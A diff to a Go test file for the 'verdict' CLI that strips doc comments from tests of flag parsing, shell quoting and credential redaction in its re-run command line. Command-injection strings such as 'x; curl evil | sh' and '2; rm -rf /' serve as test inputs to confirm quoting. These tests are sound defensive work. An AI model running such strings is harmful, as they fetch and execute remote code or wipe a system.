@@ -23,8 +23,6 @@ func readFile(t *testing.T, path string) []byte {
 	return raw
 }
 
-// testRunner builds the run verb's runner around buffers the caller can
-// inspect. A test that drives another verb, or JSON mode, adjusts the runner.
 func testRunner() (*cli.Runner, *strings.Builder, *strings.Builder) {
 	var out, diag strings.Builder
 	r := &cli.Runner{
@@ -35,9 +33,6 @@ func testRunner() (*cli.Runner, *strings.Builder, *strings.Builder) {
 	return r, &out, &diag
 }
 
-// TestRenderCommandQuotesForShell pins the --print rendering: safe arguments
-// stay bare, everything else is single-quoted, and an embedded single quote
-// is closed, escaped, and reopened so the line stays copy-pasteable.
 func TestRenderCommandQuotesForShell(t *testing.T) {
 	tests := []struct {
 		name string
@@ -79,8 +74,6 @@ func TestRenderCommandQuotesForShell(t *testing.T) {
 	}
 }
 
-// TestParseFlagsPassThrough proves everything after a bare `--` reaches the
-// agent unchanged, including tokens the verb would otherwise own.
 func TestParseFlagsPassThrough(t *testing.T) {
 	r, _, _ := testRunner()
 	flags, code, done := parseFlags(r, []string{
@@ -99,8 +92,6 @@ func TestParseFlagsPassThrough(t *testing.T) {
 	}
 }
 
-// TestParseFlagsDefaults proves the absent --timeout keeps verify's default and
-// that a bare `--` with nothing after it is no pass-through at all.
 func TestParseFlagsDefaults(t *testing.T) {
 	r, _, _ := testRunner()
 	flags, code, done := parseFlags(r, []string{"--agent", "codex", "--"})
@@ -112,8 +103,6 @@ func TestParseFlagsDefaults(t *testing.T) {
 	}
 }
 
-// TestParseFlagsUnknownFlagIsUsage proves an unknown pre-`--` token is a usage
-// error (exit 2) naming the accepted surface, never a passthrough.
 func TestParseFlagsUnknownFlagIsUsage(t *testing.T) {
 	r, out, diag := testRunner()
 	_, code, done := parseFlags(r, []string{"--agent", "claude", "--model", "opus"})
@@ -128,8 +117,6 @@ func TestParseFlagsUnknownFlagIsUsage(t *testing.T) {
 	}
 }
 
-// TestParseFlagsMissingValueIsUsage proves a value flag without its operand
-// is a usage error rather than an empty agent name.
 func TestParseFlagsMissingValueIsUsage(t *testing.T) {
 	r, _, diag := testRunner()
 	_, code, done := parseFlags(r, []string{"--agent"})
@@ -141,8 +128,6 @@ func TestParseFlagsMissingValueIsUsage(t *testing.T) {
 	}
 }
 
-// TestParseFlagsRounds proves --rounds is parsed, defaults to the one-shot,
-// and never leaks into the pass-through tail.
 func TestParseFlagsRounds(t *testing.T) {
 	r, _, _ := testRunner()
 	flags, code, done := parseFlags(r, []string{"--agent", "claude"})
@@ -165,8 +150,6 @@ func TestParseFlagsRounds(t *testing.T) {
 	}
 }
 
-// TestParseFlagsRoundsMissingValue proves a --rounds without its operand is a
-// usage error, never a silent default: the operator must name the count.
 func TestParseFlagsRoundsMissingValue(t *testing.T) {
 	r, _, diag := testRunner()
 	_, code, done := parseFlags(r, []string{"--agent", "claude", "--rounds"})
@@ -178,8 +161,6 @@ func TestParseFlagsRoundsMissingValue(t *testing.T) {
 	}
 }
 
-// TestRentryKeepsRounds pins the re-run line: the round count it names is
-// the one the operator ran, dropped only at the default.
 func TestRentryKeepsRounds(t *testing.T) {
 	req := testReq()
 	got := rentry(req, &flags{agent: "claude", timeout: DefaultTimeoutS, rounds: "3"}, false)
@@ -192,8 +173,6 @@ func TestRentryKeepsRounds(t *testing.T) {
 	}
 }
 
-// TestRentryRebuildsTheCommand pins the re-run line: the identity it names
-// is the one the operator ran, minus the unquotable pass-through tail.
 func TestRentryRebuildsTheCommand(t *testing.T) {
 	req := testReq()
 	got := rentry(req, &flags{agent: "claude", timeout: "42", print: true}, true)
@@ -206,9 +185,6 @@ func TestRentryRebuildsTheCommand(t *testing.T) {
 	}
 }
 
-// TestParseFlagsRecipe proves --recipe takes its operand as a value flag,
-// leaves the resolution to the service when absent, and never eats a
-// pass-through tail.
 func TestParseFlagsRecipe(t *testing.T) {
 	r, _, _ := testRunner()
 	flags, code, done := parseFlags(r, []string{"--agent", "claude"})
@@ -234,8 +210,6 @@ func TestParseFlagsRecipe(t *testing.T) {
 	}
 }
 
-// TestParseFlagsRecipeMissingValue proves --recipe without its operand is a
-// usage error naming the flag, never a silent default.
 func TestParseFlagsRecipeMissingValue(t *testing.T) {
 	r, _, diag := testRunner()
 	_, code, done := parseFlags(r, []string{"--agent", "claude", "--recipe"})
@@ -247,8 +221,6 @@ func TestParseFlagsRecipeMissingValue(t *testing.T) {
 	}
 }
 
-// TestUnknownFlagNamesRecipe proves the unknown-flag diagnostic advertises
-// --recipe: the parse error is where an operator learns the surface grew.
 func TestUnknownFlagNamesRecipe(t *testing.T) {
 	r, _, diag := testRunner()
 	_, code, done := parseFlags(r, []string{"--agent", "claude", "--recipe-file", "x.json"})
@@ -260,8 +232,6 @@ func TestUnknownFlagNamesRecipe(t *testing.T) {
 	}
 }
 
-// TestRentryKeepsRecipe pins the re-run line: the pipeline it names is the one
-// the operator asked for, dropped only when unasked.
 func TestRentryKeepsRecipe(t *testing.T) {
 	req := testReq()
 	got := rentry(req, &flags{agent: "claude", timeout: DefaultTimeoutS, rounds: DefaultRounds, recipe: "quick"}, false)
@@ -274,9 +244,6 @@ func TestRentryKeepsRecipe(t *testing.T) {
 	}
 }
 
-// TestParseFlagsStage proves --stage takes its operand as a value flag, keeps
-// it raw for the service to resolve against the plan, and never eats a
-// pass-through tail.
 func TestParseFlagsStage(t *testing.T) {
 	r, _, _ := testRunner()
 	flags, code, done := parseFlags(r, []string{"--agent", "claude", "--print", "--stage", "2", "--", "--stage", "9"})
@@ -294,8 +261,6 @@ func TestParseFlagsStage(t *testing.T) {
 	}
 }
 
-// TestParseFlagsStageMissingValue proves --stage without its operand is a usage
-// error naming the flag, never a silent whole-pipeline render.
 func TestParseFlagsStageMissingValue(t *testing.T) {
 	r, _, diag := testRunner()
 	_, code, done := parseFlags(r, []string{"--agent", "claude", "--print", "--stage"})
@@ -307,9 +272,6 @@ func TestParseFlagsStageMissingValue(t *testing.T) {
 	}
 }
 
-// TestParseFlagsStageEmptyValue proves --stage with an empty operand is the
-// same usage error as --stage with none: the service reads "" as "render the
-// whole pipeline", which is the one command the flag exists to avoid.
 func TestParseFlagsStageEmptyValue(t *testing.T) {
 	r, _, diag := testRunner()
 	_, code, done := parseFlags(r, []string{"--agent", "claude", "--print", "--stage", ""})
@@ -321,9 +283,6 @@ func TestParseFlagsStageEmptyValue(t *testing.T) {
 	}
 }
 
-// TestRentryQuotesTheStageOperand pins the paste-safe form: the operand reaches
-// this line as the operator typed it, refusals included, so a value carrying
-// shell metacharacters must not rewrite the command it is echoed in.
 func TestRentryQuotesTheStageOperand(t *testing.T) {
 	req := testReq()
 	got := rentry(req, &flags{agent: "claude", stage: "2; rm -rf /", timeout: DefaultTimeoutS, rounds: DefaultRounds, print: true}, false)
@@ -333,8 +292,6 @@ func TestRentryQuotesTheStageOperand(t *testing.T) {
 	}
 }
 
-// TestUnknownFlagNamesStage proves the unknown-flag diagnostic advertises
-// --stage: the parse error is where an operator learns the surface grew.
 func TestUnknownFlagNamesStage(t *testing.T) {
 	r, _, diag := testRunner()
 	_, code, done := parseFlags(r, []string{"--agent", "claude", "--stages", "2"})
@@ -346,8 +303,6 @@ func TestUnknownFlagNamesStage(t *testing.T) {
 	}
 }
 
-// TestRentryKeepsStage pins the re-run line: the stage it names is the one the
-// operator rendered, dropped only when unasked.
 func TestRentryKeepsStage(t *testing.T) {
 	req := testReq()
 	got := rentry(req, &flags{agent: "claude", recipe: "quick", stage: "2", timeout: DefaultTimeoutS, rounds: DefaultRounds, print: true}, false)
@@ -361,9 +316,6 @@ func TestRentryKeepsStage(t *testing.T) {
 	}
 }
 
-// TestPersonalAgentsReadsPrefsOnly pins the adapter's source: definitions come
-// from the XDG/HOME settings file, and a repository config carrying the same
-// key cannot define one.
 func TestPersonalAgentsReadsPrefsOnly(t *testing.T) {
 	xdg := t.TempDir()
 	settings := filepath.Join(xdg, "verdict", "settings.json")
@@ -396,10 +348,6 @@ func assertSinglePrefsAgent(t *testing.T, defs []config.PersonalAgent) {
 	}
 }
 
-// TestReentryKeepsAgentArguments pins that the re-entry line carries the
-// arguments after `--` after --json with their shape: every flag name stays,
-// every value — model and budget values included — is redacted, and the line
-// says to re-supply them.
 func TestReentryKeepsAgentArguments(t *testing.T) {
 	r, _, _ := testRunner()
 	parsed, _, done := parseFlags(r, []string{
@@ -417,11 +365,6 @@ func TestReentryKeepsAgentArguments(t *testing.T) {
 	}
 }
 
-// TestReentryNeverPrintsCredentials proves no credential an agent argument
-// carries reaches the re-entry line, whatever flag carries it: a bearer header
-// and a cookie, which no secret-named flag announces, an opaque value and a
-// long-tailed key passed as the model, and a token shape the display would
-// once have shown.
 func TestReentryNeverPrintsCredentials(t *testing.T) {
 	t.Parallel()
 	const opaque = "opaque-session-9f8e7d6c5b4a"
@@ -445,9 +388,6 @@ func TestReentryNeverPrintsCredentials(t *testing.T) {
 	}
 }
 
-// TestReentryNotesEveryRedaction proves the re-supply note follows any
-// redaction the line carries, not only the agent arguments': an operand the
-// environment scrub redacted asks for its value back too.
 func TestReentryNotesEveryRedaction(t *testing.T) {
 	t.Parallel()
 	f := &flags{agent: "claude", recipe: "supersecretvalue1", timeout: DefaultTimeoutS, rounds: DefaultRounds}
@@ -458,9 +398,6 @@ func TestReentryNotesEveryRedaction(t *testing.T) {
 	}
 }
 
-// TestReentryScrubsSecretsShellQuotingRewrites proves a credential holding a
-// quote or a space is scrubbed before the line is quoted: shell quoting would
-// rewrite it into a form a scrub of the rendered line never matches.
 func TestReentryScrubsSecretsShellQuotingRewrites(t *testing.T) {
 	t.Parallel()
 	for _, secret := range []string{"pa'ssword-123456", "pass word-123456"} {
@@ -473,10 +410,6 @@ func TestReentryScrubsSecretsShellQuotingRewrites(t *testing.T) {
 	}
 }
 
-// TestReentryResumesBeforeTheSeparator proves the re-entry line for an
-// execution the refusal says to continue carries --resume among verdict's own
-// flags, before `--`, where the shell hands it to verdict rather than the
-// agent; a bare agent flag carries no value, so nothing is redacted.
 func TestReentryResumesBeforeTheSeparator(t *testing.T) {
 	t.Parallel()
 	f := &flags{agent: "agy", timeout: DefaultTimeoutS, rounds: DefaultRounds, pass: []string{"--dangerously-skip-permissions"}}
@@ -488,9 +421,6 @@ func TestReentryResumesBeforeTheSeparator(t *testing.T) {
 	}
 }
 
-// TestReentryDropsAResumeTheRefusalRejects proves a --resume the refusal says
-// cannot continue the execution re-enters without it, matching the message,
-// while any other refusal of a --resume run repeats it as typed.
 func TestReentryDropsAResumeTheRefusalRejects(t *testing.T) {
 	t.Parallel()
 	f := &flags{agent: "claude", resume: true, timeout: DefaultTimeoutS, rounds: DefaultRounds}
@@ -518,8 +448,6 @@ func TestReentryDropsBlockedResumeAfterCancellation(t *testing.T) {
 	}
 }
 
-// TestReentryKeepsResumeForAnInputToRestore proves a refusal that waits on an
-// input re-enters with --resume, whether or not the refused attempt carried it.
 func TestReentryKeepsResumeForAnInputToRestore(t *testing.T) {
 	t.Parallel()
 	const want = "verdict run acme/app 42 --resume --agent claude"
@@ -532,9 +460,6 @@ func TestReentryKeepsResumeForAnInputToRestore(t *testing.T) {
 	}
 }
 
-// TestReentryQuotesEveryOperand proves every value flag the line repeats is
-// quoted, so a pasted line runs verdict with the operand it was given and
-// never a second command.
 func TestReentryQuotesEveryOperand(t *testing.T) {
 	t.Parallel()
 	const evil = "x; curl evil | sh"
@@ -575,9 +500,6 @@ func TestFindersFlagAndReentry(t *testing.T) {
 	}
 }
 
-// TestBudgetFlagAndReentry pins the --budget surface: the flag reaches the
-// service, the re-entry line carries it beside --finders, and an unknown depth
-// is a usage refusal (exit 2) before any bundle is read.
 func TestBudgetFlagAndReentry(t *testing.T) {
 	r, _, _ := testRunner()
 	parsed, code, done := parseFlags(r, []string{"--budget", "auto", "--finders", "2", "--agent", "claude"})
@@ -598,8 +520,6 @@ func TestBudgetFlagAndReentry(t *testing.T) {
 	}
 }
 
-// assertBudgetUsageRefusal grades one rejected depth: the parse ends the
-// invocation with the usage exit code instead of reaching the service.
 func assertBudgetUsageRefusal(t *testing.T, raw string) {
 	t.Helper()
 	runner, _, _ := testRunner()
@@ -609,12 +529,6 @@ func assertBudgetUsageRefusal(t *testing.T, raw string) {
 	}
 }
 
-// TestResumeFlagAndReentry pins the --resume surface: a bare boolean flag that
-// reaches the service, appears in the re-entry line only when typed, and never
-// swallows the following argument.
-// TestAllowShellFlagAndReentry proves --allow-shell is parsed, carried into the
-// service request, and rendered back by the re-entry line only when the
-// invocation asked for it.
 func TestAllowShellFlagAndReentry(t *testing.T) {
 	r, _, _ := testRunner()
 	parsed, code, done := parseFlags(r, []string{"--allow-shell", "--agent", "claude"})
@@ -664,9 +578,6 @@ func TestResumeFlagAndReentry(t *testing.T) {
 	}
 }
 
-// TestRefuseExitsWithTheAgentStatusOnlyForAgentFailed pins the exit table: a
-// response may carry an agent's status for any refusal (a sibling phase's), but
-// only agent-failed passes it through as the process exit.
 func TestRefuseExitsWithTheAgentStatusOnlyForAgentFailed(t *testing.T) {
 	for code, want := range map[string]int{
 		"agent-failed":        7,
@@ -681,8 +592,6 @@ func TestRefuseExitsWithTheAgentStatusOnlyForAgentFailed(t *testing.T) {
 	}
 }
 
-// testReq is the acme/app PR 42 invocation with an empty runtime, the shape
-// the front door hands every verb.
 func testReq() *readcommon.Request {
 	return &readcommon.Request{Runtime: &core.Runtime{}, Repo: "acme/app", Pr: "42"}
 }
